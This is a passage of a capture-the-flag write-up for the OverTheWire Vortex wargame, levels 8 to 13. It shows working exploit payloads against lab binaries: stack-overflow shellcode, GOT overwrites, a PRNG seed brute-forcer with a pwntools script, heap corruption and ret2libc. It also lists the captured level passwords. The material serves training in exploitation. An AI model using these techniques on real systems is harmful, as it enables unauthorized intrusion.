+<p>What we can do is put our shellcode when executing <code>strcpy</code>, and jump back to the stack to execute it. For this shellcode, what it does is that it puts the address of our another shellcode, which is going to be stored in environment variable, to the address <code>printf</code> is going to jump to. In the privileged thread, when it executes <code>printf</code>, and we can get the shell.</p>
+<p>First, we put our shellcode in the environment variable using <code>export SC=$(python -c 'print(&quot;\x90&quot;*100+&quot;\x31\xc0\x50\x68\x2f\x2f\x73\x68\x68\x2f\x62 \x69\x6e\x89\xe3\x89\xc1\x89\xc2\xb0\x0b\xcd\x80\x31\xc0\x40 \xcd\x80&quot;)')</code>.</p>
+<p><img src="/overthewire/vortex/lv8_4.png" alt="Local Picture" title="Local Picture"></p>
+<p><code>printf</code> will jump to <code>0x804a00c</code>, we can replace it with <code>0xffffdecc</code>, which is where our shellcode is stored in the environment variable. We do it with assembly code.</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span><span class="lnt">4
+</span><span class="lnt">5
+</span><span class="lnt">6
+</span><span class="lnt">7
+</span></code></pre></td>
+<td class="lntd">
+<pre class="chroma"><code class="language-nasm" data-lang="nasm"><span class="k">section</span>	<span class="nv">.text</span>
+    <span class="k">global</span> <span class="nv">_start</span>
+
+<span class="nl">_start:</span>
+    <span class="nf">mov</span> <span class="nb">ecx</span><span class="p">,</span> <span class="mh">0x804a00c</span>
+    <span class="nf">mov</span> <span class="nb">ebx</span><span class="p">,</span> <span class="mh">0xffffdecc</span>
+    <span class="nf">mov</span> <span class="p">[</span><span class="nb">ecx</span><span class="p">],</span> <span class="nb">ebx</span>
+</code></pre></td></tr></table>
+</div>
+</div><p>We use <code>nasm -f elf pwn.asm</code>, <code>ld -m elf_i386 -s -o pwn pwn.o</code> and <code>objdump -d -M intel pwn</code> to get our shellcode <code>\xb9\x0c\xa0\x04\x08\xbb\xcc\xde\xff\xff\x89\x19</code>.</p>
+<p>Later, we find we need 1036 bytes paddings to trigger buffer overflow. When we execute <code>/vortex/vortex8 $(python -c 'print(&quot;\x90&quot;*16+&quot;\xb9\x0c\xa0\x04\x08\xbb\xcc\xde\xff\xff\x89\x19&quot; +&quot;\xeb\xfe&quot;+&quot;A&quot;*1006+&quot;\x90\xce\xff\xff&quot;)')</code>, we can get the shell.</p>
+<p>The start of the stack is at <code>0xffffce90</code>, when we return to it, the shellcode on the stack will modify the address in <code>printf</code> function, and we add <code>\xeb\xfe</code> in behind to create a self-loop because if the main thread dies, then the program will terminate, and we cannot get the shell from the child process.</p>
+<p>We get the shell and the flag <code>ci41)GJhb</code>.</p>
+<br>
+<h1 id="level-9---level-10">Level 9 -&gt; Level 10</h1>
+<blockquote>
+<p>There is no information available for this level. Login to vortex.labs.overthewire.org and check it out.</p>
+</blockquote>
+<p>When we login, we will see <code>You have mail.</code>. After checking <code>/var/spool/mail</code>, we can see that there is a file <code>vortex9</code> in the directory, and it contains the password <code>5WT0}swdc</code>.</p>
+<br>
+<h1 id="level-10---level-11">Level 10 -&gt; Level 11</h1>
+<blockquote>
+<p>Read in 20 integers and write the seed used to generate those numbers in unsigned little endian format. You have a time limit of 30 seconds to do this. You must login to vortex.labs.overthewire.org</p>
+</blockquote>
+<p>If we decompile the program, we can get pseudocode as follows.</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span><span class="lnt">16
+</span><span class="lnt">17
+</span><span class="lnt">18
+</span><span class="lnt">19
+</span><span class="lnt">20
+</span><span class="lnt">21
+</span><span class="lnt">22
+</span><span class="lnt">23
+</span><span class="lnt">24
+</span><span class="lnt">25
+</span><span class="lnt">26
+</span><span class="lnt">27
+</span><span class="lnt">28
+</span><span class="lnt">29
+</span><span class="lnt">30
+</span><span class="lnt">31
+</span><span class="lnt">32
+</span><span class="lnt">33
+</span><span class="lnt">34
+</span><span class="lnt">35
+</span><span class="lnt">36
+</span><span class="lnt">37
+</span><span class="lnt">38
+</span><span class="lnt">39
+</span><span class="lnt">40
+</span><span class="lnt">41
+</span><span class="lnt">42
+</span><span class="lnt">43
+</span><span class="lnt">44
+</span><span class="lnt">45
+</span><span class="lnt">46
+</span><span class="lnt">47
+</span><span class="lnt">48
+</span><span class="lnt">49
+</span><span class="lnt">50
+</span><span class="lnt">51
+</span><span class="lnt">52
+</span><span class="lnt">53
+</span><span class="lnt">54
+</span><span class="lnt">55
+</span></code></pre></td>
+<td class="lntd">
+<pre class="chroma"><code class="language-c" data-lang="c"><span class="n">undefined4</span> <span class="nf">main</span><span class="p">(</span><span class="kt">void</span><span class="p">)</span>
+<span class="p">{</span>
+  <span class="n">clock_t</span> <span class="n">clk</span><span class="p">;</span>
+  <span class="n">time_t</span> <span class="n">magic2</span><span class="p">;</span>
+  <span class="kt">int</span> <span class="n">num</span><span class="p">;</span>
+  <span class="n">__uid_t</span> <span class="n">__suid</span><span class="p">;</span>
+  <span class="n">__uid_t</span> <span class="n">__euid</span><span class="p">;</span>
+  <span class="n">__uid_t</span> <span class="n">__ruid</span><span class="p">;</span>
+  <span class="n">uint</span> <span class="n">temp</span><span class="p">;</span>
+  <span class="n">uint</span> <span class="n">ans</span><span class="p">;</span>
+  <span class="kt">int</span> <span class="n">i</span><span class="p">;</span>
+  <span class="kt">int</span> <span class="n">magic1</span><span class="p">;</span>
+  <span class="n">uint</span> <span class="n">seed</span><span class="p">;</span>
+  <span class="n">tms</span> <span class="n">t_buf</span><span class="p">;</span>
+  <span class="kt">int</span> <span class="n">buf</span> <span class="p">[</span><span class="mi">21</span><span class="p">];</span>
+  
+  <span class="n">clk</span> <span class="o">=</span> <span class="n">times</span><span class="p">(</span><span class="o">&amp;</span><span class="n">t_buf</span><span class="p">);</span>
+  <span class="n">magic1</span> <span class="o">=</span> <span class="n">clk</span> <span class="o">+</span> <span class="n">t_buf</span><span class="p">.</span><span class="n">tms_cstime</span> <span class="o">+</span> <span class="n">t_buf</span><span class="p">.</span><span class="n">tms_utime</span> <span class="o">+</span> <span class="n">t_buf</span><span class="p">.</span><span class="n">tms_stime</span> <span class="o">+</span> <span class="n">t_buf</span><span class="p">.</span><span class="n">tms_cutime</span><span class="p">;</span>
+  <span class="n">clk</span> <span class="o">=</span> <span class="n">clock</span><span class="p">();</span>
+  <span class="n">magic1</span> <span class="o">=</span> <span class="n">magic1</span> <span class="o">+</span> <span class="n">clk</span><span class="p">;</span>
+  <span class="n">magic2</span> <span class="o">=</span> <span class="n">time</span><span class="p">((</span><span class="n">time_t</span> <span class="o">*</span><span class="p">)</span><span class="mi">0</span><span class="p">);</span>
+  <span class="n">temp</span> <span class="o">=</span> <span class="p">(</span><span class="n">uint</span><span class="p">)(</span><span class="n">magic1</span> <span class="o">+</span> <span class="n">magic2</span> <span class="o">&gt;&gt;</span> <span class="mh">0x1f</span><span class="p">)</span> <span class="o">&gt;&gt;</span> <span class="mi">24</span><span class="p">;</span>
+  <span class="n">magic1</span> <span class="o">=</span> <span class="mi">128</span> <span class="o">-</span> <span class="p">((</span><span class="n">magic1</span> <span class="o">+</span> <span class="n">magic2</span> <span class="o">+</span> <span class="n">temp</span> <span class="o">&amp;</span> <span class="mh">0xff</span><span class="p">)</span> <span class="o">-</span> <span class="n">temp</span><span class="p">);</span>
+  <span class="n">magic2</span> <span class="o">=</span> <span class="n">time</span><span class="p">((</span><span class="n">time_t</span> <span class="o">*</span><span class="p">)</span><span class="mi">0</span><span class="p">);</span>
+  <span class="n">seed</span> <span class="o">=</span> <span class="n">magic2</span> <span class="o">+</span> <span class="n">magic1</span><span class="p">;</span>
+  <span class="n">srand</span><span class="p">(</span><span class="n">seed</span><span class="p">);</span>
+  <span class="n">setvbuf</span><span class="p">(</span><span class="n">stdout</span><span class="p">,(</span><span class="kt">char</span> <span class="o">*</span><span class="p">)</span><span class="mi">0</span><span class="p">,</span><span class="mi">2</span><span class="p">,</span><span class="mi">0</span><span class="p">);</span>
+  <span class="n">i</span> <span class="o">=</span> <span class="mi">0</span><span class="p">;</span>
+  <span class="k">while</span> <span class="p">(</span><span class="n">i</span> <span class="o">&lt;</span> <span class="n">magic1</span><span class="p">)</span> <span class="p">{</span>
+    <span class="n">rand</span><span class="p">();</span>
+    <span class="n">i</span> <span class="o">=</span> <span class="n">i</span> <span class="o">+</span> <span class="mi">1</span><span class="p">;</span>
+  <span class="p">}</span>
+  <span class="n">putchar</span><span class="p">(</span><span class="sc">&#39;[&#39;</span><span class="p">);</span>
+  <span class="n">i</span> <span class="o">=</span> <span class="mi">0</span><span class="p">;</span>
+  <span class="k">while</span> <span class="p">(</span><span class="n">i</span> <span class="o">&lt;</span> <span class="mi">20</span><span class="p">)</span> <span class="p">{</span>
+    <span class="n">num</span> <span class="o">=</span> <span class="n">rand</span><span class="p">();</span>
+    <span class="n">buf</span><span class="p">[</span><span class="n">i</span><span class="p">]</span> <span class="o">=</span> <span class="n">num</span><span class="p">;</span>
+    <span class="n">printf</span><span class="p">(</span><span class="s">&#34; %08x,&#34;</span><span class="p">,</span><span class="n">buf</span><span class="p">[</span><span class="n">i</span><span class="p">]);</span>
+    <span class="n">i</span> <span class="o">=</span> <span class="n">i</span> <span class="o">+</span> <span class="mi">1</span><span class="p">;</span>
+  <span class="p">}</span>
+  <span class="n">puts</span><span class="p">(</span><span class="s">&#34;]&#34;</span><span class="p">);</span>
+  <span class="n">alarm</span><span class="p">(</span><span class="mi">30</span><span class="p">);</span>
+  <span class="n">read</span><span class="p">(</span><span class="mi">0</span><span class="p">,</span><span class="o">&amp;</span><span class="n">ans</span><span class="p">,</span><span class="mi">4</span><span class="p">);</span>
+  <span class="k">if</span> <span class="p">(</span><span class="n">ans</span> <span class="o">==</span> <span class="n">seed</span><span class="p">)</span> <span class="p">{</span>
+    <span class="n">__suid</span> <span class="o">=</span> <span class="n">geteuid</span><span class="p">();</span>
+    <span class="n">__euid</span> <span class="o">=</span> <span class="n">geteuid</span><span class="p">();</span>
+    <span class="n">__ruid</span> <span class="o">=</span> <span class="n">geteuid</span><span class="p">();</span>
+    <span class="n">setresuid</span><span class="p">(</span><span class="n">__ruid</span><span class="p">,</span><span class="n">__euid</span><span class="p">,</span><span class="n">__suid</span><span class="p">);</span>
+    <span class="n">execlp</span><span class="p">(</span><span class="s">&#34;/bin/sh&#34;</span><span class="p">,</span><span class="s">&#34;sh&#34;</span><span class="p">,</span><span class="s">&#34;-i&#34;</span><span class="p">,</span><span class="mi">0</span><span class="p">);</span>
+  <span class="p">}</span>
+  <span class="k">else</span> <span class="p">{</span>
+    <span class="n">puts</span><span class="p">(</span><span class="s">&#34;Nope, try again&#34;</span><span class="p">);</span>
+  <span class="p">}</span>
+  <span class="k">return</span> <span class="mi">0</span><span class="p">;</span>
+<span class="p">}</span>
+</code></pre></td></tr></table>
+</div>
+</div><p>First, we can create a C program to find the seed with brute force. We can find that magic1 is always between 100 and 400, and magic2 is the second passed from a fixed time, so if we execute the program right after <code>/vortex/vortex10</code>, we can get nearly the same magic2, add 5 seconds at most.</p>
+<p>We create a program nearly the same as the pseudocode, except that we are not sure the real magic1 and magic2, so we give it a range to seed, from <code>seed - 300 to seed + 5 + 300</code>, which matches the restriction of magic1 and magic2.</p>
+<p>Besides, since we can execute <code>rand()</code>, which is directly related to <code>magic1</code>, with no time gaps, we can give <code>magic1</code> a range from <code>100 to 400</code>.</p>
+<p>seq_num1 and seq_num2 are the first and second number printed out from <code>/vortex/vortex10</code>.</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span><span class="lnt">16
+</span><span class="lnt">17
+</span><span class="lnt">18
+</span><span class="lnt">19
+</span><span class="lnt">20
+</span><span class="lnt">21
+</span><span class="lnt">22
+</span><span class="lnt">23
+</span><span class="lnt">24
+</span><span class="lnt">25
+</span><span class="lnt">26
+</span><span class="lnt">27
+</span><span class="lnt">28
+</span><span class="lnt">29
+</span><span class="lnt">30
+</span><span class="lnt">31
+</span><span class="lnt">32
+</span><span class="lnt">33
+</span><span class="lnt">34
+</span><span class="lnt">35
+</span><span class="lnt">36
+</span><span class="lnt">37
+</span><span class="lnt">38
+</span><span class="lnt">39
+</span><span class="lnt">40
+</span><span class="lnt">41
+</span><span class="lnt">42
+</span><span class="lnt">43
+</span><span class="lnt">44
+</span><span class="lnt">45
+</span><span class="lnt">46
+</span><span class="lnt">47
+</span><span class="lnt">48
+</span></code></pre></td>
+<td class="lntd">
+<pre class="chroma"><code class="language-c" data-lang="c"><span class="cp">#include</span> <span class="cpf">&lt;stdio.h&gt;</span><span class="cp">
+</span><span class="cp">#include</span> <span class="cpf">&lt;stdlib.h&gt;</span><span class="cp">
+</span><span class="cp">#include</span> <span class="cpf">&lt;time.h&gt;</span><span class="cp">
+</span><span class="cp">#include</span> <span class="cpf">&lt;sys/times.h&gt;</span><span class="cp">
+</span><span class="cp"></span>
+<span class="kt">int</span> <span class="nf">main</span><span class="p">(</span><span class="kt">int</span> <span class="n">argc</span><span class="p">,</span> <span class="kt">char</span><span class="o">*</span> <span class="n">argv</span><span class="p">[]){</span>
+    <span class="n">clock_t</span> <span class="n">clk</span><span class="p">;</span>
+    <span class="n">time_t</span> <span class="n">magic2</span><span class="p">;</span>
+    <span class="n">uint</span> <span class="n">temp</span><span class="p">;</span>
+    <span class="kt">int</span> <span class="n">magic1</span><span class="p">;</span>
+    <span class="n">uint</span> <span class="n">seed</span><span class="p">;</span>
+    <span class="k">static</span> <span class="k">struct</span> <span class="n">tms</span> <span class="n">t_buf</span><span class="p">;</span>
+    <span class="kt">int</span> <span class="n">num1</span><span class="p">,</span> <span class="n">num2</span><span class="p">;</span>
+    <span class="kt">int</span> <span class="n">seed_tmp</span><span class="p">;</span>
+    <span class="kt">int</span> <span class="n">i</span><span class="p">,</span> <span class="n">j</span><span class="p">;</span>
+
+
+    <span class="n">clk</span> <span class="o">=</span> <span class="n">times</span><span class="p">(</span><span class="o">&amp;</span><span class="n">t_buf</span><span class="p">);</span>
+    <span class="n">magic1</span> <span class="o">=</span> <span class="n">clk</span> <span class="o">+</span> <span class="n">t_buf</span><span class="p">.</span><span class="n">tms_cstime</span> <span class="o">+</span> <span class="n">t_buf</span><span class="p">.</span><span class="n">tms_utime</span> <span class="o">+</span> <span class="n">t_buf</span><span class="p">.</span><span class="n">tms_stime</span> <span class="o">+</span> <span class="n">t_buf</span><span class="p">.</span><span class="n">tms_cutime</span><span class="p">;</span>
+    <span class="n">clk</span> <span class="o">=</span> <span class="n">clock</span><span class="p">();</span>
+    <span class="n">magic1</span> <span class="o">=</span> <span class="n">magic1</span> <span class="o">+</span> <span class="n">clk</span><span class="p">;</span>
+    <span class="n">magic2</span> <span class="o">=</span> <span class="n">time</span><span class="p">((</span><span class="n">time_t</span> <span class="o">*</span><span class="p">)</span><span class="mi">0</span><span class="p">);</span>
+    <span class="n">temp</span> <span class="o">=</span> <span class="p">(</span><span class="n">uint</span><span class="p">)(</span><span class="n">magic1</span> <span class="o">+</span> <span class="n">magic2</span> <span class="o">&gt;&gt;</span> <span class="mh">0x1f</span><span class="p">)</span> <span class="o">&gt;&gt;</span> <span class="mi">24</span><span class="p">;</span>
+    <span class="n">magic1</span> <span class="o">=</span> <span class="mi">128</span> <span class="o">-</span> <span class="p">((</span><span class="n">magic1</span> <span class="o">+</span> <span class="n">magic2</span> <span class="o">+</span> <span class="n">temp</span> <span class="o">&amp;</span> <span class="mh">0xff</span><span class="p">)</span> <span class="o">-</span> <span class="n">temp</span><span class="p">);</span>
+    <span class="n">magic2</span> <span class="o">=</span> <span class="n">time</span><span class="p">((</span><span class="n">time_t</span> <span class="o">*</span><span class="p">)</span><span class="mi">0</span><span class="p">);</span>
+    <span class="n">seed</span> <span class="o">=</span> <span class="n">magic2</span> <span class="o">+</span> <span class="n">magic1</span><span class="p">;</span>
+
+    <span class="c1">//printf(&#34;magic1: %d, magic2: %ld, seed: %d\n&#34;, magic1, magic2, seed);
+</span><span class="c1"></span>    <span class="kt">int</span> <span class="n">seq_num1</span> <span class="o">=</span> <span class="n">strtol</span><span class="p">(</span><span class="n">argv</span><span class="p">[</span><span class="mi">1</span><span class="p">],</span> <span class="nb">NULL</span><span class="p">,</span> <span class="mi">16</span><span class="p">);</span>
+    <span class="kt">int</span> <span class="n">seq_num2</span> <span class="o">=</span> <span class="n">strtol</span><span class="p">(</span><span class="n">argv</span><span class="p">[</span><span class="mi">2</span><span class="p">],</span> <span class="nb">NULL</span><span class="p">,</span> <span class="mi">16</span><span class="p">);</span>
+
+    <span class="k">for</span><span class="p">(</span><span class="n">seed_tmp</span> <span class="o">=</span> <span class="n">seed</span> <span class="o">-</span> <span class="mi">300</span><span class="p">;</span> <span class="n">seed_tmp</span> <span class="o">&lt;</span> <span class="n">seed</span> <span class="o">+</span> <span class="mi">5</span> <span class="o">+</span> <span class="mi">300</span><span class="p">;</span> <span class="o">++</span><span class="n">seed_tmp</span><span class="p">){</span>
+        <span class="k">for</span><span class="p">(</span><span class="n">i</span> <span class="o">=</span> <span class="mi">100</span><span class="p">;</span> <span class="n">i</span> <span class="o">&lt;</span> <span class="mi">400</span><span class="p">;</span> <span class="o">++</span><span class="n">i</span><span class="p">){</span>
+            <span class="n">srand</span><span class="p">(</span><span class="n">seed_tmp</span><span class="p">);</span>
+            <span class="k">for</span><span class="p">(</span><span class="n">j</span> <span class="o">=</span> <span class="mi">0</span><span class="p">;</span> <span class="n">j</span> <span class="o">&lt;</span> <span class="n">i</span><span class="p">;</span> <span class="o">++</span><span class="n">j</span><span class="p">){</span>
+                <span class="n">rand</span><span class="p">();</span>
+            <span class="p">}</span>
+            <span class="n">num1</span> <span class="o">=</span> <span class="n">rand</span><span class="p">();</span>
+            <span class="n">num2</span> <span class="o">=</span> <span class="n">rand</span><span class="p">();</span>
+            <span class="k">if</span><span class="p">(</span><span class="n">num1</span> <span class="o">==</span> <span class="n">seq_num1</span> <span class="o">&amp;&amp;</span> <span class="n">num2</span> <span class="o">==</span> <span class="n">seq_num2</span><span class="p">){</span>
+                <span class="n">printf</span><span class="p">(</span><span class="s">&#34;Get it !!!</span><span class="se">\n</span><span class="s">&#34;</span><span class="p">);</span>
+                <span class="n">printf</span><span class="p">(</span><span class="s">&#34;Seed: %d</span><span class="se">\n</span><span class="s">&#34;</span><span class="p">,</span> <span class="n">seed_tmp</span><span class="p">);</span>
+                <span class="k">return</span> <span class="mi">0</span><span class="p">;</span>
+            <span class="p">}</span>
+
+        <span class="p">}</span>
+    <span class="p">}</span>
+<span class="p">}</span>
+</code></pre></td></tr></table>
+</div>
+</div><p>Later, we can create a python program to wrap it up. We use it to execute <code>/vortex/vortex10</code> and get the first and second number. We pass the data to another process <code>/tmp/l3o/pwn</code>, which is the C program provided above, to find the seed.</p>
+<p>When we find the seed, we pack it in <code>unsigned int, little endian</code>, and send it pack to <code>/vortex/vortex10</code>, and finally, we can get the shell and the flag <code>%8sLEszy9</code>.</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span><span class="lnt">16
+</span><span class="lnt">17
+</span><span class="lnt">18
+</span></code></pre></td>
+<td class="lntd">
+<pre class="chroma"><code class="language-python" data-lang="python"><span class="kn">from</span> <span class="nn">pwn</span> <span class="kn">import</span> <span class="o">*</span>
+<span class="kn">import</span> <span class="nn">struct</span>
+
+<span class="n">p</span> <span class="o">=</span> <span class="n">process</span><span class="p">(</span><span class="s1">&#39;/vortex/vortex10&#39;</span><span class="p">)</span>
+<span class="n">data</span> <span class="o">=</span> <span class="n">p</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="s1">&#39;]&#39;</span><span class="p">)</span>
+<span class="k">print</span><span class="p">(</span><span class="n">data</span><span class="p">)</span>
+<span class="n">data</span> <span class="o">=</span> <span class="n">data</span><span class="p">[</span><span class="mi">1</span><span class="p">:]</span><span class="o">.</span><span class="n">replace</span><span class="p">(</span><span class="s1">&#39; &#39;</span><span class="p">,</span><span class="s1">&#39;&#39;</span><span class="p">)</span><span class="o">.</span><span class="n">split</span><span class="p">(</span><span class="s1">&#39;,&#39;</span><span class="p">)</span>
+<span class="n">num1</span> <span class="o">=</span> <span class="n">data</span><span class="p">[</span><span class="mi">0</span><span class="p">]</span>
+<span class="n">num2</span> <span class="o">=</span> <span class="n">data</span><span class="p">[</span><span class="mi">1</span><span class="p">]</span>
+
+<span class="n">p2</span> <span class="o">=</span> <span class="n">process</span><span class="p">([</span><span class="s1">&#39;/tmp/l3o/pwn&#39;</span><span class="p">,</span> <span class="n">num1</span><span class="p">,</span> <span class="n">num2</span><span class="p">])</span>
+<span class="n">p2</span><span class="o">.</span><span class="n">recvline</span><span class="p">()</span>
+<span class="n">seed</span> <span class="o">=</span> <span class="n">p2</span><span class="o">.</span><span class="n">recvline</span><span class="p">()</span>
+<span class="n">seed</span> <span class="o">=</span> <span class="nb">int</span><span class="p">(</span><span class="n">seed</span><span class="o">.</span><span class="n">split</span><span class="p">(</span><span class="s1">&#39; &#39;</span><span class="p">)[</span><span class="mi">1</span><span class="p">])</span>
+
+<span class="n">ans</span> <span class="o">=</span> <span class="n">struct</span><span class="o">.</span><span class="n">pack</span><span class="p">(</span><span class="s1">&#39;&lt;I&#39;</span><span class="p">,</span> <span class="n">seed</span><span class="p">)</span>
+<span class="n">p</span><span class="o">.</span><span class="n">send</span><span class="p">(</span><span class="n">ans</span><span class="p">)</span>
+<span class="n">p</span><span class="o">.</span><span class="n">interactive</span><span class="p">()</span>
+</code></pre></td></tr></table>
+</div>
+</div><br>
+<h1 id="level-11---level-12">Level 11 -&gt; Level 12</h1>
+<blockquote>
+<p>You must corrupt the heap in order to gain arbitrary control of this program. Do recall, the application is using phkmalloc.</p>
+</blockquote>
+<p><img src="/overthewire/vortex/lv11_1.png" alt="Local Picture" title="Local Picture"></p>
+<p>We find that we can have 2052 bytes paddings in <code>argv[1]</code>, after that, it will be a segmentation fault.</p>
+<p>The reason is that the address stored in <code>s</code>, which is going to be the place to store <code>argv[2]</code>, will be modified.</p>
+<p>What we can do is that we can make that address to an ideal place, which is the address <code>exit@plt</code> is going to jump, and write the address of our shellcode in it.</p>
+<p><img src="/overthewire/vortex/lv11_2.png" alt="Local Picture" title="Local Picture"></p>
+<p>First, we store our shellcode in the environment variable with <code>export SC=$(python -c 'print(&quot;\x90&quot;*100+&quot;\x31\xc0\x50\x68\x2f\x2f\x73\x68\x68\x2f\x62 \x69\x6e\x89\xe3\x89\xc1\x89\xc2\xb0\x0b\xcd\x80\x31\xc0\x40\xcd \x80&quot;)')</code>, and the address is <code>0xffffdeca</code>.</p>
+<p>Besides, there is a gap between the address we give and the address going to store <code>argv[2]</code>. For example, when executing <code>/vortex/vortex11 $(python -c 'print(&quot;A&quot;*2052+&quot;\xfc\xbf\x04\x08&quot;)') $(python -c 'print(&quot;BBBB&quot;)')</code>, it will actually store <code>BBBB</code> in <code>0x804c03c</code>, so we need to input <code>0x0804bfe8</code> to store the content in <code>0x0804c028</code>.</p>
+<p>Later, we can run <code>/vortex/vortex11 $(python -c 'print(&quot;A&quot;*2052+&quot;\xe8\xbf\x04\x08&quot;)') $(python -c 'print(&quot;\xca\xde\xff\xff&quot;)')</code> to get the shell and the flag. The content stored in <code>0x0804c028</code> will be changed to <code>0xffffdeca</code>, which is where we put our shellcode.</p>
+<p>We can get the flag <code>nKV95q]dx</code>.</p>
+<br>
+<h1 id="level-12---level-13">Level 12 -&gt; Level 13</h1>
+<blockquote>
+<p>Exploit this level knowing that the stack is not executable. You must login to vortex.labs.overthewire.org to complete this level..</p>
+</blockquote>
+<p>If we decompile the program, we can find that pseudocode is exactly the same as <code>Level 8 -&gt; Level 9</code>, but this time, the stack is not executable.</p>
+<p><img src="/overthewire/vortex/lv8_1.png" alt="Local Picture" title="Local Picture"></p>
+<p><img src="/overthewire/vortex/lv8_2.png" alt="Local Picture" title="Local Picture"></p>
+<p><img src="/overthewire/vortex/lv8_3.png" alt="Local Picture" title="Local Picture"></p>
+<p>We can use <code>strcpy</code> to make <code>printf</code> jump to <code>system</code>, and create an executable called <code>%d</code>.</p>
+<p>In this challenge, we need 1036 bytes paddings to control EIP. However, there is a problem, the address of <code>strcpy</code> contains <code>\x00</code>, so I cannot use it directly.</p>
+<p>I execute <code>$(python -c 'print(&quot;A&quot;*1032+&quot;\xe4\xd2\xff\xff&quot;+&quot;\xb1\x86\x04\x08&quot; +&quot;\x0c\xa0\x04\x08&quot;+&quot;\xe8\xd2\xff\xff&quot;+&quot;\xb0\x3e\xfc\xf7&quot;+ &quot;\xf4\xd2\xff\xff&quot;+&quot;\xf4\xd2\xff\xff&quot;+&quot;/bin/sh&quot;)')</code> to get the password, let me explain how it works.</p>
+<p>When the function <code>unsafecode</code> is finished, ebp will go to <code>0xffffd2e4</code>, which is the address of hex string <code>\xe8\xd2\xff\xff</code> on the stack. EIP will go to <code>0x080486b1</code>, which is the code in <code>unsafecode</code> to call <code>strcpy</code>. The destination will be <code>0x0804a00c</code>, and it contains the address where <code>printf</code> is going to jump. The source will be <code>0xffffd2e8</code>, which contains hex string <code>\xb0\x3e\xfc\xf7</code>, and it is the address of <code>system</code>. So the next time <code>printf</code> is executed, it will execute <code>system(&quot;%d\n&quot;, 0)</code>. After <code>strcpy</code>, the parent process will go to <code>&quot;\xb0\x3e\xfc\xf7&quot;+&quot;\xf4\xd2\xff\xff&quot;+&quot;\xf4\xd2\xff\xff&quot;+&quot;/bin/sh&quot;</code>, and will execute a shell because <code>0xf7fc3eb0</code> is the address of <code>system</code> and <code>0xffffd2f4</code> is the address of the string <code>/bin/sh</code>. We can spawn a shell to wait for the child process trigger our system call.</p>
+<p>We create an executable named <code>%d</code>, and it will get password for us. Besides, we need to do <code>export PATH=&quot;/tmp/l3o:$PATH&quot;</code> for <code>system(&quot;%d\n&quot;, 0)</code> to find our executable.</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span><span class="lnt">4
+</span></code></pre></td>
+<td class="lntd">
+<pre class="chroma"><code class="language-bash" data-lang="bash"><span class="c1">#/bin/sh</span>
+
+<span class="nb">echo</span> <span class="s2">&#34;Success&#34;</span>
+cat /etc/vortex_pass/vortex13
+</code></pre></td></tr></table>
+</div>
+</div><p>So later we can get the password <code>jMyg12=nB</code>.</p>
+<br>
+<h1 id="level-13---level-14">Level 13 -&gt; Level 14</h1>
+<blockquote>
+<p>How big is your shellcode? This level has a non-executable stack. You must login to vortex.labs.overthewire.org to complete this level.</p>
+</blockquote>
+<p>If we decompile the program, we can get pseudocode as follows.</p>
+<p><img src="/overthewire/vortex/lv13_1.png" alt="Local Picture" title="Local Picture"></p>
+<p><img src="/overthewire/vortex/lv13_2.png" alt="Local Picture" title="Local Picture"></p>
+<p>The stack is not executable, and there are only 20 bytes for us to put on the stack. Moreover, in the main function, it erases all the environment variables, and we are not able to pass arguments when we run the program. Finally, in <code>strchr</code>, there is <code>allowed</code>, which contains <code>ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz 0123456789%.$\n</code>. If one of our input character is not in this string, it will not execute <code>printf</code>, but exit directly. This challenge is really a difficult one.</p>
+<p>However, I found that it actually put the program name <code>/vortex/vortex13</code> on the bottom of the stack, it could be a chance by creating a symbolic link with an ideal name.</p>
+<p>By creating a symbolic link with <code>ln -s /vortex/vortex13 $(python -c 'print(&quot;\x48\xde\xff\xff&quot;+&quot;\x78\xde\xff\xff&quot;+&quot;\x70\x2e\xe6\xf7&quot;+ &quot;\xf5\xdf\xff\xff&quot;+&quot;\xf5\xdf\xff\xff&quot;+&quot;D&quot;+&quot;sh&quot;)')</code> and using the following program, we can get the shell. I will explain how to do that.</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span></code></pre></td>
+<td class="lntd">
+<pre class="chroma"><code class="language-c" data-lang="c"><span class="cp">#include</span><span class="cpf">&lt;unistd.h&gt;</span><span class="cp">
